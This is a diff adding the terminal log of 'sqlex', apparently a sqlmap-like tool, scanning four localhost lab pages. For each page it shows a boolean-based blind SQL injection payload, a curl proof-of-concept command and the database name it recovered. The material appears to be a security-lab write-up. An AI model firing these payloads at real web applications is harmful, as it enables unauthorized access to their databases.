@@ -1,0 +1,66 @@
+$ sqlex -m '/mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/labs/bulk-targets.txt' -b --flush-session --threads 4 --current-db
+
+
+[INFO] target 1/4: http://127.0.0.1:8000/mysql/product?id=1
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 07706=7706
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2007706%3D7706'
+
+[INFO] current database: 'shop'
+
+[STATS] 58 requests in 0.8s
+
+[INFO] target 2/4: http://127.0.0.1:8000/pg/product?id=1
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : PostgreSQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 06747=6747
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2006747%3D6747'
+
+[INFO] current database: 'public'
+
+[STATS] 73 requests in 0.7s
+
+[INFO] target 3/4: http://127.0.0.1:8081/Less-1/?id=1
+[INFO] testing 'GET' parameter 'id'
+[INFO] heuristic detected possible DBMS: MySQL
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 03358=3358-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8081/Less-1/?id=1%27%20AND%2003358%3D3358--%20wXyW'
+
+[INFO] current database: 'security'
+
+[STATS] 86 requests in 0.4s
+
+[INFO] target 4/4: http://127.0.0.1:8000/mysql/error?id=1
+[INFO] testing 'GET' parameter 'id'
+[INFO] heuristic detected possible DBMS: MySQL
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 09751=9751
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/error?id=1%20AND%2009751%3D9751'
+
+[INFO] current database: 'shop'
+
+[STATS] 56 requests in 0.7s
+
+[exit=0] [wall=2.6s]
